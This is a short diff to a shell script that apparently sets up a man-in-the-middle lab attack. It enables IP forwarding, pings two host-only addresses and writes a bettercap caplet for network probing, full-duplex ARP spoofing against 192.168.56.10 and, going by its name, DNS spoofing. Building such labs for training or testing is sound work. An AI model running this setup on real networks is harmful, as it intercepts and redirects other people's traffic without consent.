@@ -26,7 +26,11 @@ set -e
 sudo systemctl stop mitm-dns-attack.service 2>/dev/null || true
 sudo systemctl reset-failed mitm-dns-attack.service 2>/dev/null || true
 sudo sysctl -w net.ipv4.ip_forward=1 >/dev/null
+ping -c 1 -W 2 192.168.56.1 >/dev/null 2>&1 || true
+ping -c 1 -W 2 192.168.56.10 >/dev/null 2>&1 || true
 cat <<'CAPLET' > /tmp/mitm-dns-spoof.cap
+net.probe on
+sleep 2
 set arp.spoof.fullduplex true
 set arp.spoof.internal true
 set arp.spoof.targets 192.168.56.10
